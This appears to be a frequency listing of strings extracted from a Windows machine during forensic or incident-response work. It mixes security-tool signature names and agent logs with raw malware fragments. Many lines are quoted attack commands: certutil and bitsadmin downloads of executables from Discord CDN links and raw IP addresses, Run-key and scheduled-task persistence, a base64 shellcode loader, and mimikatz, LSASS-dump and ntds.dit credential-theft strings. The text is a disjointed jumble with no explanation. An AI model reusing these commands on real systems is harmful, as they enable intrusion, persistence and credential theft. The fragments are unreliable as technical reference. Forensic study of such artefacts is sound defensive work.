+      2 certutil -urlcache
+      2 &certutil-f-decode
+      2 certutilExploit:Script/S
+      2 certutil.exe -urlcache -split -f ""https://cdn.discordapp.com/attachments/1015550142734159955/1016204043674210314/
+      2 ("certutil.exe -urlcache -split -f 
+      2 !certutil.exeQ
+      2 certutil.exe -decode
+      2 certutil.exe,Certutil Execute: Certutil.exe is a legitimate built-in command-line program to manage certificates in Windows - ATT&CK T1105:T1140:T1553.004:S0160
+      2 (certutil-decode
+      2 certutil -decode
+      2 certutilB
+      2  certutil
+      2 certutil'
+      2 CD_<REDACTED-B64>.987.1749911603.422
+      2 CD_<REDACTED-B64>.2757.1698525132.954
+      2 CD_<REDACTED-B64>.2691.3259528941.1579
+      2 CD_<REDACTED-B64>.2686.2436548461.720
+      2 c!c_primitive..anguagepack_31bf3856ad364e35_10.0.26100.1_99114132cfd22ff2
+      2 capitalgroup.com3adidas.comadidas.com3agamer.com.twgamer.com.tw3amcatholic.net3ammessenger.com3atripadvisor.com.ph3aunderground.com3ayfair.comwayfair.com3bbillboard.combillboard.com3beenterprise.com3beentertainment.combsmentertainment.com3bench.comubench.com3blair.comblair.com3brapartments.com3c3academy.com3caacademy.com3chaos.comchaos.com3cimmoveis.com.brscimoveis.com.br3clicksign.comclicksign.co
+      2 cannot authenticate SCRAM-SHA-256 server signature: %qproto: ChunkedSeries: wiretype end group for non-groupinvalid temporality and type combination for metric %qredis: timed out trying to mark connection as unusableno pool provided, cannot remove connection, closing itcannot represent infinity value of 0 ** y, where y < 0The auth method requested in a bind request is unknownreader clean stopping 
+      2 c534991199f5e45J>re
+      2     but is hidden from `schtasks /query` and the GUI (Tarrask,
+      2 bitsadmin_transfer
+      2 bitsadmin /transfer
+      2  \""&bitsadmin/resume"""
+      2 bitsadmin.exe /transfer
+      2 \bitsadmin.exe
+      2  bitsadmin)
+      2 binary.Encode: some values are not fixed-sized in type binary.Append: some values are not fixed-sized in type expected AttrValue to be of type string, got %T insteadexpected NextToken to be of type string, got %T insteadPaths to a kubeconfig. Only required if out-of-cluster.add_cloud_metadata: hosting provider type not detected.subscriptionID is required to create a new azure clientUnable to initi
+      2 berchchisel.com^
+      2 Bdpowershell.exe Invoke-WebRequest -Uri
+      2 B684C95BF8661E{99111
+      2 AwSetMiniDumpOnlyForProcess
+      2 AwSetMiniDumpOnlyForDirectory
+      2 AwSetMiniDumpOnly
+      2 ATTRIBUTE:SIGA:MISL:DownloadString:S1
+      2 #ATTR_00010250
+      2 apsdk::Logger::WriteExceptionMiniDump
+      2 apsdk::ap_MiniDumpLogSettings
+      2 ANSIschtasks /Run /TN "RunAppAtStartup"I
+      2 amd64_a353ae2d597b88dcbfcf7523def2b606_31bf3856ad364e35_none_dc3e8d95a5899112
+      2 !#ALF:Y2V:SBousseaden/HKTL_mimikatz_memssp_hookfn
+      2  991160},"9
+      2 91d2991186bd0
+      2 90E99111F4BFC15
+      2 )8MiniDumpWithUnl2
+      2 8kubeconfig_file
+      2 <80991118
+      2 7BD6DD861EC2DA619911 X63F41769EE0
+      2 7`650,"p95":29641510250,"pw)
+      2 759C609911EE
+      2 @70.74399911983244j
+      2 6ED","value":1},{"op":"add","path":"/settings/UTCAllow:::9EDBDEEBCB8D041B","value":2},{"op":"add","path":"/settings/UTCAllow:::9EDE6B549AABCE93","value":2},{"op":"add","path":"/settings/UTCAllow:::9EDF7F7A355FA360","value":3},{"op":"add","path":"/settings/UTCAllow:::9EE645C2EC1F67DB","value":1},{"op":"add","path":"/settings/UTCAllow:::9EEAACC52E134132","value":1},{"op":"add","path":"/settings/UTCA
+      2 6D095A44CD4E3C39ED80F9911C9B0D12
+      2 66A19911B
+      2 5B3E99115A
+      2 5a9aaff76f3555f7c188299116f896%
+      2 503aab399911R-d
+      2 4ad4c335-c86a-4376-8726-5deb14c335ab","input":"winlog","provider":"Microsoft-Windows-PowerShell/Operational","received_events_count":{"histogram":{"count":4,"max":56,"mean":17,"median":5,"min":2,"p75":43.75,"p95":56,"p99":56,"p999":56,"stddev":22.594247055390007}},"received_events_total":68,"source_lag_time":{"histogram":{"count":68,"max":1162361800,"mean":495307501.4705882,"median":325393450,"min
+      2 47FED854670p"	49911748T
+      2 470BBC85599119Fju
+      2 '45AA5AX!991112C232E5E604D20CD2FC
+      2 432008719991125
+      2 >4129911439
+      2 4$MiniDump
+      2 36D799115F25455CB7905917A
+      2 2("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordap
+      2 2ce79b16195c1b5e67bf00199117a369
+      2 =2ac99114\videoO
+      2 '2AC9911_
+      2 29911D7
+      2 20f43829911a4f2f706a7e1594508d3e6b28bf810dac7266
+      2 2049911Mu
+      2 1},{"op":"add","path":"/settings/UTCAllow:::E00C62865E7C9496","value":3},{"op":"replace","path":"/settings/UTCAllow:::E00C876933401ED0","value":3},{"op":"add","path":"/settings/UTCAllow:::E018C706CEF1ACEA","value":3},{"op":"add","path":"/settings/UTCAllow:::E01A8C78A95E7186","value":1},{"op":"add","path":"/settings/UTCAllow:::E022FEFE5A68E980","value":3},{"op":"add","path":"/settings/UTCAllow:::E0
+      2 1b5e67bf00199117a36
+      2 199110-
+      2 164161.78082}},"discarded_events_total":0,"errors_total":0,"events_pipeline_filtered_total":0,"events_pipeline_published_total":24,"events_pipeline_total":24,"id":"winlog-windows.windows_defender-4ad4c335-c86a-4376-8726-5deb14c335ab::winlog-windows.windows_defender-4ad4c335-c86a-4376-8726-5deb14c335ab","input":"winlog","provider":"Microsoft-Windows-Windows Defender/Operational","received_events_co
+      2 @11199115409427891
+      2 ://110.41.170.231:8000/beacon.bin.encschtasksshutdown
+      2 0 -Settings $settings;schtasks /run /TN
+      2 0schtasks/run/tn
+      2 061025083246
+      2 <061025083035Z
+      2 $MiniDump
+      2 $FfResult = Invoke-WebRequestWithRootCaVerification "$CloudGateway/commands/isenabled?machineId=$MachineId&orgId=$OrgId"
+      1 \zz9911
+      1 zx7af96f46d83c1946797de99112a45fc
+      1 "Z>= Shell("cmd /c certutil.exe -urlcache -split -f ""https://upc7are.anondns.net/c/Lespovpn.exe"
+      1 Z\\.\pipe\ahexecwinexesvc\\.\pipe\ntvrargument domain error (domain)incorrect runas credentials!#OFN:certutil.exe
+      1 ; ZONEVERSION: unbalanced braceAPL.Prefixes: %wCNAME.Target: %wCSYNC.Serial: %wDHCID.Digest: %wDNAME.Target: %wDNSKEY.Flags: %wDS.Algorithm: %wEID.Endpoint: %wHTTPS.Target: %wISDN.Address: %wKEY.Protocol: %wKX.Exchanger: %wLOC.HorizPre: %wLOC.Latitude: %wLOC.Altitude: %wNAPTR.Regexp: %wNINFO.ZSData: %wRRSIG.Labels: %wRRSIG.KeyTag: %wSMIMEA.Usage: %wSRV.Priority: %wTA.Algorithm: %wTKEY.KeySize: %wT
+      1 z!#NRI:ARTEXSqlProbe.A
+      1 Z@MiniDumpWriteDump
+      1 zl("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordapp.com/attachments/1015550142734159955/1016204043674210314/
+      1 .zip"-c"%temp%"config.b64&&certutil-decode-f"%temp%\config.b64
+      1 ZEF99115FB808626
+      1 ZEF99115FB8086
+      1 z{'cmd.exe /k powershell -ep bypass -file "' + ps1path + '"', "REG_SZ")var ps1path = temp + "\\" + fso.GetTempName().replace(".tmp", ".ps1");shell.RegWrite("<REDACTED-B64>", "Off", "REG_SZ");shell.RegWrite("HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\" + regname,var regname = "Update Drivers NVIDEO_" + suffix
+      1 |Yyschtasks /create /f /sc ONLOGON /RL HIGHEST /tn MSASCui /tr "'s
+      1 ystem32\certutil-decod
+      1 yrclone config reconnectRCLONEgithub.com/rclone/rcloneg
+      1 y!#NRI:ARTEXWebShellResponse.A
+      1 yed by Treasury before certification.
+      1 yBehavior:Win32/OfficeTemplateInjcLaunchbitsadmin.A!Ofn
+      1 xt"&&certutil-f-decode"%temp%\encoded.txt""%temp%\cmd.bat"&&del"%temp%\encoded.txt"&&"%temp%\cmd.bat"&&del"%temp%\cmd.bat
+      1 XOand other devices settings	*|bluel	10250
+      1 x!#NRI:ARTEXScriptUpload.A
+      1 x!#NRI:ARTEXAgent.B
+      1 <?xml version="1.0" encoding="utf-8"?><rg:licenseGroup xmlns:rg="urn:mpeg:mpeg21:2003:01-REL-R-NS"><r:license xmlns:r="urn:mpeg:mpeg21:2003:01-REL-R-NS" licenseId="{412044da-ff7e-484a-8c35-f77371025093}" xmlns:sx="urn:mpeg:mpeg21:2003:01-REL-SX-NS" xmlns:mx="urn:mpeg:mpeg21:2003:01-REL-MX-NS" xmlns:sl="http://www.microsoft.com/DRM/XrML2/SL/v2" xmlns:tm="http://www.microsoft.com/DRM/XrML2/TM/v2"><r
+      1 .xml/tn'microsoftedgeupdatetaskmachinecore6645'start-sleep1schtasks/run/tn"microsoftedgeupdatetaskmachinecore6645"start-process"
+      1 xMiniDumpWriteDump
+      1 xecve(htt{"level":"info","msg":"Receiver C.a6836ef7ad698993: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s","time":"2026-12-07T03:57:53Z"}
+      1 xBehavior:Win32/Mhstacertutil.B!Ofn
+      1 xBehavior:Win32/Mhstacertutil.B
+      1 x86_netfx4-kb2600217.se_core_b03f5f7f11d50a3a_4.0.0.0_none_9003dbafa6829911
+      1 |x7af96f46d83c1946797de99112a45fc
+      1 x64/mimikatz.exex
+      1 x2ce79b16195c1b5e67bf00199117a36
+      1 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getTimes
+      1 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getMemCounters
+      1 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getHandle
+      1 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getCmdLine
+      1 W{"version":"1.0","timestampUTC":"2026-12-07T02:57:17.215Z","aggregateStatus":{"guestAgentStatus":{"version":"2.7.41491.1243","status":"Ready","formattedMessage":{"lang":"en-US","message":"GuestAgent is running and processing the extensions."},"lastStatusUploadMethod":"HostGA Plugin - Default","lastStatusUploadTime":"2026-12-07T02:57:02.201Z","updateStatus":{"expectedVersion":"2.7.41491.1243","sta
+      1 w= Shell("cmd /c certutil.exe -urlcache -split -f ""http://3.110.216.64/pray/rlx/loader/uploads/
+      1 W= Shell("cmd /c certutil.exe -urlcache -split -f ""
+      1 wow64_smsvchost_b03f5f7f11d50a3a_4.0.15912.0_none_99110ee1fe0e6023
+      1 wow64_microsoft-windows-provisioningcore_31bf3856ad364e35_10.0.26100.9818_none_61448799114ae581
+      1 wow64_microsoft-windows-eapttls.resources_31bf3856ad364e35_10.0.26100.1_en-us_03ff99112aa3f07c
+      1 wow64_microsoft-windows-certutil_31bf3856ad364e35_none_7ab60c21e170dcef-
+      1 wow64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.9818_none_5b70ab0a17e451c5
+      1 wow64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.1591_none_5b99ad6617c42c0b
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_none_e617d3fb906f24cdw.h
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.9818_none_f2fd341ef0f3caf7
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.1_none_5459e3b4a959687e
+      1 WMI|Win32_ProcessStartup
+      1 WMI|Win32_Process
+      1 wmicrosoft.windows.certsrv.certutilcertutil.pdbcertutil -importcert -?!#ALF:Trojan:Win32/Injector.MFP!MTB
+      1 "winm" + "gmts:Win32_Process") +"winm" + "gmts:Win3" + "2_Process") +"winm" + 
+      1 + "winm" + "gmts:Win32_ProcessStartup")
+      1 ("winm" + "gmts:Win32_Process").,
+      1 winmgmts:\\localhost\root\SecurityCenter2cmd.exe /c bitsadmin /transfer %RANDOM% /Download /PRIORITY HIGHADD HKLM\Software\Microsoft\Windows\CurrentVersion\Run /vcmd /c setx.exe UPLKVARIABLEaHR5cDovL
+      1 winmgmts:\\localhost\root\SecurityCenter2cmd.exe /c bitsadmin /transfer %RANDOM% /Download /PRIORITY HIGHADD HKLM\Software\#&l
+      1 {"winlog-system_application-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"winlog-system_application-b8e28bec-b6c6-4bc5-828d-28b152c871d6::winlog-system_application-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"batch_read_period":{"histogram":{"count":20,"max":921381072900,"mean":144768230405,"median":28103715700,"min":1043271900,"p75":200383267775,"p95":913877877954.9999,"p99":921381072900,"p999":921381072900
+      1 WinHttpReq.Open "GET", myURL, False, "username", "password"http://192.168.100.5/testdata.txtSaveToFile "C:\Users\Enigma\source\repos\02rev\mytest.txt", 2 ' 1PowerShell -Command ""{Invoke-WebRequest -Uri http://192.168.100.5/testdata.txt -OutFileEnviron("USERPROFILE") & "\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\NetLogger.exe
+      1 *|windows update settings	*|windows updare	10250
+      1 windows/ntds/ntds.ditw
+      1  \windows\ntds\ntds.dit%temp%
+      1 \\Windows\\CurrentVersion\\RunW
+      1 %windir%\system32\schtasks.exe
+      1 %windir%\system32\bitsadmin.exe
+      1   Win32_Process WMI object.
+      1 Win32_Process WMI object.
+      1   Win32_ProcessStartTrace and enriches them with parent and call chain
+      1 Win32_ProcessStartTrace and enriches them with parent and call chain
+      1     # Win32_Processor
+      1 Win32_Process -Filter "Name=powershell.ex ...
+      1 Win32_ProcessCommandLineC
+      1  + ":Win32_Process")
+      1  WHERE Name='yupdate.exe'schtasks /create /tn "Yandex
+      1 W"/c certutil -urlcache -split -fhttps://docs.itshealthpro.com/endpoint/
+      1 W^a= Shell("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordapp.com/attachments/1015550142734159955/1016204043674210314/
+      1 v!#SLF:SuspNodeJs.C!schtasks
+      1 {VSELECT * FROM AntiVirusProduct/TR "cmd /c bitsadmin /transfer SunOne /Download /PRIORITY HIGH http://\System /v EnableLUA /t REG_DWORD /d 0 /f/notify.php?adds=cmd /c reg.exe ADD HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v 
+      1 [{"version":"1","timestampUTC":"2026-12-06T18:12:12.8521516Z","status":{"name":"RunCommand_26","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"secure=True user=l.mansour workday=0"}},{"name":"StdErr",
+      1 [{"version":"1","timestampUTC":"2026-12-06T16:38:41.2545309Z","status":{"name":"RunCommand_20","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"200 https://velociraptor-client.agenticir.si/server.pem\n
+      1 [{"version":"1","timestampUTC":"2026-12-06T14:24:13.5954328Z","status":{"name":"RunCommand_9","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"user:  USERNAME              SESSIONNAME        ID  STATE 
+      1 [{"version":"1","timestampUTC":"2026-12-06T13:55:59.8582343Z","status":{"name":"RunCommand_0","operation":"Command Execution Finished","status":"success","code":1,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":""}},{"name":"StdErr","status":"success","code":0,"formatte
+      1 {"version":"1.0","timestampUTC":"2026-12-07T04:23:53.427Z","aggregateStatus":{"guestAgentStatus":{"version":"2.7.41491.1243","status":"Ready","formattedMessage":{"lang":"en-US","message":"GuestAgent is running and processing the extensions."},"lastStatusUploadMethod":"HostGA Plugin - Default","lastStatusUploadTime":"2026-12-07T04:23:38.420Z","updateStatus":{"expectedVersion":"2.7.41491.1243","stat
+      1 {"version":"1.0","timestampUTC":"2026-12-07T03:55:05.675Z","aggregateStatus":{"guestAgentStatus":{"version":"2.7.41491.1243","status":"Ready","formattedMessage":{"lang":"en-US","message":"GuestAgent is running and processing the extensions."},"lastStatusUploadMethod":"HostGA Plugin - Default","lastStatusUploadTime":"2026-12-07T03:54:50.613Z","updateStatus":{"expectedVersion":"2.7.41491.1243","stat
+      1 {"version":"1.0","timestampUTC":"2026-12-07T03:40:04.617Z","aggregateStatus":{"guestAgentStatus":{"version":"2.7.41491.1243","status":"Ready","formattedMessage":{"lang":"en-US","message":"GuestAgent is running and processing the extensions."},"lastStatusUploadMethod":"HostGA Plugin - Default","lastStatusUploadTime":"2026-12-07T03:39:49.545Z","updateStatus":{"expectedVersion":"2.7.41491.1243","stat
+      1 {"version":"1.0","timestampUTC":"2026-12-07T03:12:19.576Z","aggregateStatus":{"guestAgentStatus":{"version":"2.7.41491.1243","status":"Ready","formattedMessage":{"lang":"en-US","message":"GuestAgent is running and processing the extensions."},"lastStatusUploadMethod":"HostGA Plugin - Default","lastStatusUploadTime":"2026-12-07T03:12:04.575Z","updateStatus":{"expectedVersion":"2.7.41491.1243","stat
+      1 {"version":"1.0","timestampUTC":"2026-12-07T02:42:16.328Z","aggregateStatus":{"guestAgentStatus":{"version":"2.7.41491.1243","status":"Ready","formattedMessage":{"lang":"en-US","message":"GuestAgent is running and processing the extensions."},"lastStatusUploadMethod":"HostGA Plugin - Default","lastStatusUploadTime":"2026-12-07T02:42:01.317Z","updateStatus":{"expectedVersion":"2.7.41491.1243","stat
+      1 velociraptor-client.agenticir.siQ
+      1 velociraptor-client.agenticir.sihttp://ye1.c.lencr.org/35.crl
+      1 velociraptor-client.agenticir.si:4439000\n"
+      1 V("cmd /c certutil.exe -urlcache -split -f ""http://18.193.102.232/de/
+      1 .vbs","true");iwshshell3.run("schtasks/create/scminute/mo1/tnskype/tr"c:\users\abby\appdata\roaming\
+      1 .vbs".Run cmd"schtasks /create /F /sc minute /mo"powershell 
+      1               "value": -0.130624199110599
+      1 va|CredentialKatz(MiniDump)?\.pdb$
+      1 utput.Path AS {"level":"info","msg":"Receiver C.a6836ef7ad698993: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s","time":"2026-12-07T04:17:09Z"}
+      1     "UTCAllow:::FB7666FA36991139": 1,
+      1     "UTCAllow:::E080CC70489911BC": 3,
+      1     "UTCAllow:::C70BBC85599119FE": 1,
+      1     "UTCAllow:::74B85FD899115FD6": 1,
+      1 us":"StatusOK","status_time":"2026-12-07T04:19:27.703944Z","attributes":{}},"receiver:metricbeatreceiver/_agent-component/http/metrics-monitoring":{"healthy":true,"status":"StatusOK","status_time":"2026-12-07T04:20:18.9911181Z","attributes":{"inputs":{"metrics-monitoring-agent":{"error":"","status":"StatusOK"},"metrics-monitoring-edot-collector":{"error":"","status":"StatusOK"},"metrics-monitoring
+      1 username : %wzsearch for lsass processmimikatz 2.0 alpha (x64)
+      1 Usage : sysret.exe <option> <argument>Windows Kernel Intel x64 Sysret Vulnerability (MS12-042)Exploited by ShahriyarHackTool:Win64/ATPMiniDump!lsa
+      1 url='https://nsoftonline.com/mcr/shiparticulars.exe'powershell.exe -ExecutionPolicy Bypass -Command ='C:\Users\USER\Documents\shiparticulars.exe'; Invoke-WebRequestStart-Proc(H
+      1             <Unstage package="Microsoft-Windows-Client-Desktop-Required-Package001020~31bf3856ad364e35~amd64~~10.0.26100.1" update="<REDACTED-B64>"/>
+      1 u!#NRI:ARTEXDiagnosticCallback.A
+      1 ]::Unicode.GetString([Convert]::FromBase64String('UwBvAHUAcgBjAGUARgBpAHIAZQBTAHUAeAA=')))
+      1 umimikatz_custom_command
+      1 (uel	10250
+      1 uC=*27FA923C1CDA4C7","value":3},{"op":"add","path":"/settings/UTCAllow:::22800DEAFE41E068","value":1},{"op":"replace","path":"/settings/UTCAllow:::2284DF0EBF8FEDC9","value":3},{"op":"replace","path":"/settings/UTCAllow:::2287C8BDE7DC2371","value":1},{"op":"add","path":"/settings/UTCAllow:::228BB9661B6EE8BE","value":1},{"op":"add","path":"/settings/UTCAllow:::228D99D006997A6A","value":1},{"op":"add
+      1 ublic\vip4ymtqlncertutil-decodedocument.pdfdzbiz1hrmj.rarimagesx-panfoe5fec6r5dpfrbxqgkmtzdv6v0okc-inul-ydzbiz1hrmj.rarc:\users\public\vip4ymtqln
+      1 U0Win32_Process6$
+      1 t("wscript.shell").run("certutil.exe/decode
+      1 ttribute or grant 'get' on namespaces/kube-systemOutput is -1 if <0, 1 if >0 and 0 for 0.
+      1 ttps://onedrive.live.com/download?resid=f4cf4c394dbd52e0%21141&authkey=!afezsv1i0xwmptk','c:\\users\\public\\png');certutil-decodehexc:\\users\\public\\pngc:\\users\\public\\test.exe12;startc:\\users\\public\\test.exe;
+      1 ])ts')), }{"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:02:25Z"}
+      1 t= Shell("cmd /c certutil.exe -urlcache -split -f ""http://2.58.149.2/1.exe""
+      1 Tschtasks
+      1 )try:subprocess.run(['schtasks','/delete','/tn',watchdog_task,'/f'],capture_output=true,creationflags=subprocess.create_no_window)
+      1 try{start-process"bitsadmin.exe"-argumentlist"/transferlegitjob/download/prioritynormal`"$url`"`"$tempzip
+      1 @'try&'schtasks.exe''/create''/sc''minute''/mo'
+      1 true","0","cmd.exe/ccertutil-urlcache-split-fhttps://
+      1 }"""&_"/tr""cmd/cbitsadmin/transfert%random%/download/priorityhigh%uplkvariable%%systemroot%\%upvariable%.tmp"&_"&rundll32.exe%systemroot%\%upvariable%.tmp,#
+      1 Tquickpcoptimizer.com/register/QuickPCOptimizer.inischtasks.exe /create /f /tn "QuickPCOptimizer Scan Reminder!#HSTR:Trojan:MSIL/AgentTesla.AAD8!MTB
+      1 .tostring("hh:mm")schtasks/create/tn$
+      1 t!#NRI:ARTEXProbeMarker.A
+      1 tn$taskname/f>$null2>&1schtasks/create/tn$taskname/tr
+      1 TMiniDumpWriteDump failME2H
+      1 tLngs: #599116#5A463A region wa
+      1 Tl":79,"events_pipeline_total":79,"winlog-system_security-b8e28bec-b6c6-4bc5-828d-28b152c871d6::winlog-system_security-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"batch_read_period":{"histogram":{"count":1323,"max":11005410900,"mean":2510695008.7890625,"median":2002226000,"min":46736900,"p75":3002971925,"p95":6003891675,"p99":8005942600,"p999":11005399915,"stddev":1742150344.250121}},"events_pipeline_
+      1 tive\cmd.exe/c"powershellstart-processschtasks.exe-argumentlist"/run/tn\microsoft\windows\diskcleanup\silentcleanup/i
+      1 thm="http://www.w3.org/tr/1999/rec-xslt-19991116">
+      1 test/releases/download/exe/msiexec.exe$Destination = "$env:USERPROFILE\Downloads\msiexec.exeInvoke-WebRequest -Uri $Url -OutFile $Destination!#ALFPER:HackTool:Win32/HeavyPass.B!dha
+      1 TermsGprotobuf:"bytes,110250375,rep,name=terms,proto3" json:"terms,omitempty"
+      1 teobject("wscript.shell")'settheprogramnameanddownloadurlprogramname="svchost.exe"downloadurl="https://github.com/samet10r/proxylistforchecker/raw/main/asyncclient.exe"'setthepathfortempfoldertempfolder=objshell.expandenvironmentstrings("%temp%")'downloadtheprogramusingcertutilobjshell.run"cmd.exe/ccertutil-urlcache-split-f"&downloadurl&""&tempfolder&"
+      1 teobject("wscript.shell")cmds=wshshell.run("bitsadmin/transferamijob/download/priorityhigh
+      1 temtemp_%random%"echo>"%temp%\.b64"certutil-decode"%temp%\.b64""%temp%\.bat">nul2>&1
+      1 !#TEL:SCRIPT/WmiLaunchPowershell_DownloadString.A
+      1 !#TEL:PWS:Win64/ChromeKatzMiniDump.A
+      1 tdimfilefile="%temp%"+"\xclient.exe"createobject("wscript.shell").run"bitsadmin.exe/transfer8http://195.211.191.54/imabsiungmyrdp.exe"+file,0,truecreateobject("wscript.shell").runfile
+      1 tdimfilefile="%temp%"+"\fuckyouboobiesohyeahhh.vbs"createobject("wscript.shell").run"bitsadmin.exe/transfer8http://195.211.191.54/big%20boobies%20go%20sexy%20mode.vbs"+file,0,truecreateobject("wscript.shell").runfile
+      1 ]Tcall MiniDumpWriteDump:Q
+      1 T!#BM_CopyRenamedIName_bitsadmin.exe
+      1 tBehavior:Win32/Schmcertutil.A!Ofn
+      1 tatebindllschtasks/delete/tnstatebindll/
+      1 tasklist /vsysteminfonet localgroup administratorsnet user administratorregedit -e regsvr32 /s /u CreateObject("WScript.Shell").RegWritebitsadmin /rawreturn /transfer getfilewmic qfe list fullwmic share getwmic nteventlog getwevtutil cl sc query type= servicearp -a a
+      1 ta.LogonType", Logon_Account="x=>x.EventData.Logon_Account", MachineName="x=>x.EventData.MachineName", MemberName="x=>x.EventData.MemberName", MemberSid="x=>x.EventData.MemberSid", Message="x=>x.EventData", ModifyingApplication="x=>x.EventData.ModifyingApplication", NewName="x=>x.EventData.NewName", NewTemplateContent="x=> Event.EventData.NewTemplateContent", NewUacValue="x=>x.EventData.NewUacValu
+      1 t7af96f46d83c1946797de99112a45f
+      1 sz40schtasks /run /tn 
+      1 @syswow64\schtasks.exesystem32\schtasks.exeupdates\\appdata\local\temp\
+      1 =[System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String
+      1 [System.Text.Encoding]::Unicode.GetString([System.Convert]::FromBase64String($
+      1  = [System.Text.Encoding]::Unicode.GetString([System.Convert]::FromBase64String($
+      1 System.Management.Automation.Runspaces.DotNetTypes_Format_Ps1Xml+<ViewsOf_Microsoft_Management_Infrastructure_CimInstance_root_cimv2_Win32_Process>d__30
+      1 '[System.Convert]::FromBase64String("/OiCAAAAYInlMcBki1Awi1IMi1IUi3IoD7dKJjH/::GetDelegateForFunctionPointer((
+      1 [system.Convert]::FromBase64String[
+      1 \System32\schtasks.exe /run /tn "WindowsUpgradeWorker"TrojanDownloader:Win64/CosmicPulse.BE!dha
+      1 %system32%\dpapimig.exe;%system32%\dsmgmt.exe;%system32%\easinvoker.exe;%system32%\netplwiz.exe;%system32%\ntdsutil.exe
+      1 %system32%\dfsrdiag.exe;%system32%\dsdbutil.exe;%system32%\esentutl.exe;%system32%\tieringengineservice.exe;%system32%\ntdsutil.exe
+      1 %system32%\change.exe;%system32%\chglogon.exe;%system32%\chgport.exe;%system32%\dcdiag.exe;%system32%\dsdbutil.exe;%system32%\driverquery.exe;%system32%\eventcreate.exe;%system32%\getmac.exe;%system32%\gpresult.exe;%system32%\ksetup.exe;%system32%\net.exe;%system32%\net1.exe;%system32%\netdom.exe;%system32%\ntdsutil.exe;%system32%\openfiles.exe;%system32%\query.exe;%system32%\quser.exe;%system32%\
+      1 %system32%\certutil.exe;%system32%\efsui.exe;%system32%\mstsc.exe;%system32%\rekeywiz.exe
+      1 %system32%\certutil.exe;%system32%\cipher.exe;%system32%\csvde.exe;%system32%\dcdiag.exe;%system32%\dsdbutil.exe;%system32%\efsui.exe;%system32%\gpfixup.exe;%system32%\net1.exe;%system32%\netdom.exe;%system32%\netplwiz.exe;%system32%\ntdsutil.exe;%system32%\rekeywiz.exe;%system32%\repadmin.exe;%system32%\systempropertiesadvanced.exe;%system32%\winrs.exe;%system32%\wsmanhttpconfig.exe;%system32%\ws
+      1 %system32%\certutil.exe;%system32%\change.exe;%system32%\chglogon.exe;%system32%\chgport.exe;%system32%\credwiz.exe;%system32%\dcdiag.exe;%system32%\deviceenroller.exe;%system32%\dpapimig.exe;%system32%\easinvoker.exe;%system32%\net.exe;%system32%\net1.exe;%system32%\netdom.exe;%system32%\netplwiz.exe;%system32%\query.exe;%system32%\quser.exe;%system32%\qwinsta.exe;%system32%\raserver.exe;%system3
+      1 %system32%\certreq.exe;%system32%\certutil.exe;%system32%\repadmin.exe
+      1 %system32%\certreq.exe;%system32%\certutil.exe;%system32%\clipup.exe;%system32%\dmcertinst.exe;%system32%\dnscmd.exe;%system32%\dsregcmd.exe;%system32%\sgrmbroker.exe;%system32%\filehistory.exe
+      1 %system32%\bootim.exe;%system32%\cleanmgr.exe;%system32%\dsdbutil.exe;%system32%\ntdsutil.exe;%system32%\recoverydrive.exe;%system32%\resetengine.exe;%system32%\rstrui.exe;%system32%\sdclt.exe;%system32%\srtasks.exe;%system32%\systemreset.exe;%system32%\vssadmin.exe;%system32%\vssvc.exe;%system32%\wbengine.exe;%programfiles%\avira\antivirus\avshadow.exe
+      1 %system32%\bootim.exe;%system32%\certutil.exe;%system32%\cmdl32.exe;%system32%\expand.exe;%system32%\extrac32.exe;%system32%\iesettingsync.exe;%system32%\licensingdiag.exe;%system32%\makecab.exe;%system32%\msdt.exe;%system32%\musnotification.exe;%system32%\musnotificationux.exe;%system32%\netsh.exe;%system32%\plasrv.exe;%system32%\pnputil.exe;%system32%\reagentc.exe;%system32%\recdisc.exe;%system3
+      1 %system32%\bootcfg.exe;%system32%\dcdiag.exe;%system32%\dfsrdiag.exe;%system32%\driverquery.exe;%system32%\dsmgmt.exe;%system32%\eventcreate.exe;%system32%\getmac.exe;%system32%\gpresult.exe;%system32%\iesettingsync.exe;%system32%\net.exe;%system32%\ntdsutil.exe;%system32%\openfiles.exe;%system32%\pnpunattend.exe;%system32%\rdpclip.exe;%system32%\rekeywiz.exe;%system32%\repadmin.exe;%system32%\sdc
+      1 \system32\bitsadmin.exe
